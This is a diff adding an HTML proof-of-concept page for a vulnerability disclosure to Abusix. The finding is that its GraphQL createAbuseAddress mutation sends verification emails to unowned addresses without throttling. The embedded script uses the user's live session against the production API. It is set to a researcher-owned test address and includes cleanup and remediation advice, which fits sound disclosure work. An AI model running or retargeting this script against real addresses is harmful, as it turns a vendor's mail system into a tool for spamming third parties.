@@ -1,0 +1,132 @@
+<!doctype html>
+<meta charset="utf-8">
+<title>Abusix A-01 PoC — Unverified abuse-address registration triggers mail-send</title>
+<style>
+body{font-family:ui-sans-serif,system-ui,sans-serif;max-width:860px;margin:2em auto;padding:0 1em;line-height:1.5;color:#1b1f23}
+h1,h2{line-height:1.2}
+pre{background:#0e1116;color:#e6edf3;padding:1em;border-radius:6px;overflow:auto;font-size:13px}
+.warn{background:#fff4d8;border-left:4px solid #e0a800;padding:.7em 1em;margin:1em 0}
+.ok{background:#e6ffed;border-left:4px solid #22863a;padding:.7em 1em;margin:1em 0}
+button{font-size:14px;padding:.6em 1em;border-radius:6px;border:1px solid #0366d6;background:#0366d6;color:#fff;cursor:pointer}
+button:hover{background:#0256b3}
+button:disabled{background:#999;cursor:not-allowed;border-color:#999}
+#out{white-space:pre-wrap;word-break:break-all}
+</style>
+
+<h1>Abusix A-01 PoC</h1>
+<p><strong>Finding:</strong> <code>createAbuseAddress</code> mutation on <code>app.abusix.com/next-api/graphql</code> accepts
+any syntactically-valid email address and immediately dispatches a verification email from Abusix infrastructure to that
+address, with no domain-ownership check and no cross-account debounce.</p>
+
+<div class="warn">
+<strong>Before running:</strong> Open this file by navigating to it with the SAME Firefox / Chrome profile
+that is already logged in to <code>https://app.abusix.com/</code>. This page will call the production GraphQL
+endpoint using the current user's session. Do not run on an account you do not own.
+</div>
+
+<div class="warn">
+<strong>Victim targets below are examples.</strong> The default victim list targets the researcher's own address
+(<code>bb-selftest-&lt;ts&gt;@mailinator.com</code>), which safely demonstrates the issue without touching
+third-party abuse desks. Only change this to a non-owned address with explicit approval from the vendor.
+</div>
+
+<h2>Controls</h2>
+<p>
+<button id="run">1. Register + list</button>
+<button id="cleanup" disabled>2. Cleanup (remove all added)</button>
+</p>
+<pre id="out">[idle]</pre>
+
+<script>
+const out = document.getElementById('out');
+let lastIds = [];
+
+function log(...a){
+  out.textContent += '\n' + a.map(x => typeof x === 'string' ? x : JSON.stringify(x, null, 2)).join(' ');
+  out.scrollTop = out.scrollHeight;
+}
+
+async function getToken() {
+  const r = await fetch('https://app.abusix.com/next-api/auth/refresh-token',
+    {method:'POST', credentials:'include',
+     headers:{'Content-Type':'application/json'}, body:'{}'});
+  if (!r.ok) throw new Error('refresh-token failed: '+r.status+' (are you logged in?)');
+  return (await r.json()).accessToken;
+}
+
+async function gql(token, query, variables) {
+  const r = await fetch('https://app.abusix.com/next-api/graphql',
+    {method:'POST', credentials:'include',
+     headers:{'Content-Type':'application/json','Authorization':'Bearer '+token},
+     body: JSON.stringify({query, variables})});
+  return {status:r.status, body: await r.json()};
+}
+
+document.getElementById('run').onclick = async () => {
+  out.textContent = '[running...]';
+  try {
+    const token = await getToken();
+    log('[+] accessToken acquired ('+token.length+' bytes)');
+    // Default: single researcher-owned test address. Change at your own risk and with vendor approval.
+    const targets = ['bb-selftest-' + Date.now() + '@mailinator.com'];
+    log('[+] targets:', targets);
+    for (const addr of targets) {
+      const res = await gql(token,
+        'mutation($i:CreateAbuseAddressInput!){createAbuseAddress(input:$i)}',
+        {i:{address: addr}});
+      log('--- add', addr, '[HTTP '+res.status+'] ---');
+      log(res.body);
+    }
+    const list = await gql(token,
+      'query{abuseAddresses(limit:50){id address verifiedAt verificationSentAt}}', {});
+    log('--- list ---');
+    log(list.body);
+    lastIds = (list.body?.data?.abuseAddresses || []).map(a => a.id);
+    document.getElementById('cleanup').disabled = lastIds.length === 0;
+    log('\n[+] run complete — observe verificationSentAt timestamps are populated for addresses that are NOT owned by the signed-in account.');
+  } catch (e) {
+    log('[!] error:', e.message);
+  }
+};
+
+document.getElementById('cleanup').onclick = async () => {
+  try {
+    const token = await getToken();
+    for (const id of lastIds) {
+      const res = await gql(token,
+        'mutation($i:Int!){removeAbuseAddress(abuseAddressId:$i)}', {i:id});
+      log('--- rm', id, '[HTTP '+res.status+'] ---');
+      log(res.body);
+    }
+    const list = await gql(token,
+      'query{abuseAddresses(limit:50){id address}}', {});
+    log('--- final list ---');
+    log(list.body);
+    log('\n[+] cleanup complete.');
+    document.getElementById('cleanup').disabled = true;
+    lastIds = [];
+  } catch (e) {
+    log('[!] error:', e.message);
+  }
+};
+</script>
+
+<h2>What the PoC shows</h2>
+<ol>
+<li>Acquires a WorkOS-issued access token via the authenticated <code>POST /next-api/auth/refresh-token</code>.</li>
+<li>Issues the <code>createAbuseAddress</code> mutation, the same one the UI at <code>/networks/contacts</code> uses.</li>
+<li>Reads back the <code>abuseAddresses</code> list; each newly-added row has <code>verifiedAt: null</code> but
+<code>verificationSentAt</code> populated with the exact dispatch timestamp.</li>
+</ol>
+
+<h2>Expected secure behavior</h2>
+<p>At minimum, either (a) defer the first verification mail until a domain-ownership check completes
+on the mutation's <code>address</code>, or (b) throttle verification sends per account and per destination-domain
+across all accounts. Dedup is currently per-account only, so attacker accounts rotate around it trivially.</p>
+
+<h2>Cleanup</h2>
+<p>The "Cleanup" button removes every address listed by the current account via
+<code>removeAbuseAddress(abuseAddressId: Int!)</code>. Confirmed working during disclosure (2026-11-25);
+final state was an empty <code>abuseAddresses</code> list.</p>
+
+<p><em>Last updated: 2026-11-25. Researcher: dannyshine1028@outlook.com. Contact via Abusix VDP (security@abusix.com).</em></p>
